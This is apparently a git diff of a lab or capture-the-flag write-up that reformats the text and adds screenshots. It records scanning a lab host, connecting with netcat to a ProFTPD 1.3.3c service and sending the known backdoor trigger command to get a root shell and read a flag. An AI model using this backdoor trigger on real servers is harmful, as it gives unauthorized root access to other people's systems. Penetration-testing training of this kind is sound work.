@@ -67,9 +67,8 @@ The objective was to identify exposed network services, enumerate SSH and Samba,
 
 Started with an Nmap scan against the target to identify open ports and running services.
 
-```bash
 nmap 10.10.10.7
-```
+<img width="1388" height="1044" alt="Screenshot 2026-12-11 175630" src="https://github.com/user-attachments/assets/834bf3db-ce4b-4d22-862d-2bd53ce5d303" />
 
 The scan identified the following open ports:
 
@@ -112,9 +111,7 @@ Investigated the FTP service running on port 2021.
 
 The service scan identified:
 
-```text
 ProFTPD 1.3.3c Server
-```
 
 This version was particularly interesting because ProFTPD 1.3.3c was associated with a compromised-source backdoor.
 
@@ -126,13 +123,13 @@ Searched for known vulnerabilities affecting ProFTPD 1.3.3c.
 
 Identified an Exploit-DB entry:
 
-```text
 EDB-ID: 15662
 Application: ProFTPD 1.3.3c
 Vulnerability: Compromised Source Backdoor
 Type: Remote Code Execution
 Platform: Linux
-```
+
+<img width="2560" height="1416" alt="Screenshot 2026-12-11 181638" src="https://github.com/user-attachments/assets/5fbdc9be-7af2-4ca5-b268-4a0975d5fb07" />
 
 The vulnerability involved a compromised ProFTPD source distribution that contained a backdoor.
 
@@ -146,9 +143,10 @@ https://www.exploit-db.com/exploits/15662
 
 Further investigation of the vulnerability revealed the backdoor trigger command:
 
-```text
 HELP ACIDBITCHEZ
-```
+
+<img width="703" height="495" alt="schermata-2010-12-02-a-153817" src="https://github.com/user-attachments/assets/726cc78d-c4fd-468c-8277-8ecd678db977" />
+
 
 The compromised ProFTPD service was designed to execute the backdoor functionality when it received this specially crafted FTP command.
 
@@ -160,17 +158,15 @@ Used Netcat to establish a direct connection to the target FTP service.
 
 Executed the following command:
 
-```bash
 nc -nv 10.10.10.7 2021
-```
+
+<img width="1380" height="396" alt="Screenshot 2026-12-11 181552" src="https://github.com/user-attachments/assets/427895d8-b712-4bd8-9e36-c93df0944e82" />
 
 The connection was successfully established.
 
 The server returned the ProFTPD banner:
 
-```text
 220 ProFTPD 1.3.3c Server
-```
 
 This confirmed that the target was running the identified vulnerable service.
 
@@ -178,9 +174,7 @@ This confirmed that the target was running the identified vulnerable service.
 
 After establishing the FTP connection, sent the identified backdoor trigger command:
 
-```text
 HELP ACIDBITCHEZ
-```
 
 Finding:
 
@@ -197,47 +191,33 @@ After obtaining the shell, identified the target operating system and kernel inf
 
 Executed:
 
-```bash
 uname -a
-```
 
 Output identified:
 
-```text
 Linux joker 4.15.0-45-generic
-```
 
 The hostname was confirmed as:
 
-```text
 Joker
-```
 
 ### 9. Root Privilege Verification
 
 Verified the current user:
 
-```bash
 whoami
-```
 
 Output:
 
-```text
 root
-```
 
 Further verified the user and group privileges:
 
-```bash
 id
-```
 
 Output:
 
-```text
 uid=0(root) gid=0(root) groups=0(root),65534(nogroup)
-```
 
 Finding:
 
@@ -251,29 +231,23 @@ Finding:
 
 Navigated to the root user's directory:
 
-```bash
 cd /root
-```
 
 Listed the available files:
 
-```bash
 ls
-```
 
 The directory contained several files with random-looking names, along with:
 
-```text
 flag.txt
-```
 
 ### 11. Final Flag Discovery
 
 Read the final flag:
 
-```bash
 cat flag.txt
-```
+
+<img width="1126" height="304" alt="Screenshot 2026-12-11 181531" src="https://github.com/user-attachments/assets/162f8b62-b938-490c-a264-9979f28ffb8d" />
 
 **Final Flag:**
 
